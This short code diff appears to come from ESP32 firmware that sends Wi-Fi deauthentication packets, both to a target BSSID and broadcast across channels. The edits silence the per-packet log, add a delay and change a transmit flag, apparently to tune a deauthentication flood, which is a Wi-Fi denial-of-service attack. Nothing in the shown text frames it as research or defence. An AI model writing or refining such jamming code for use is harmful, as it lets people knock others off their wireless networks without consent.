@@ -117,9 +117,10 @@ void sendDeauth(uint8_t* bssid, uint8_t channel) {
         if (err != ESP_OK) {
             Serial.printf("Failed to send deauth packet: %d\n", err);
         } else {
-            Serial.printf("Deauth packet sent to BSSID %02X:%02X:%02X:%02X:%02X:%02X on channel %d\n",
-                          bssid[0], bssid[1], bssid[2], bssid[3], bssid[4], bssid[5], channel);
+            //Serial.printf("Deauth packet sent to BSSID %02X:%02X:%02X:%02X:%02X:%02X on channel %d\n",
+            //              bssid[0], bssid[1], bssid[2], bssid[3], bssid[4], bssid[5], channel);
         }
+        delay(1);
     }
 }
 
@@ -132,7 +133,7 @@ void broadcastDeauth() {
       Serial.printf("Failed to set WiFi channel\n", err);
       return;
     }
-    err = esp_wifi_80211_tx(WIFI_IF_STA, deauthPacket, DEAUTH_PACKET_SIZE, false);
+    err = esp_wifi_80211_tx(WIFI_IF_STA, deauthPacket, DEAUTH_PACKET_SIZE, true);
     if (err != ESP_OK) Serial.printf("tx err: %d\n", err);
     delay(1);
   }
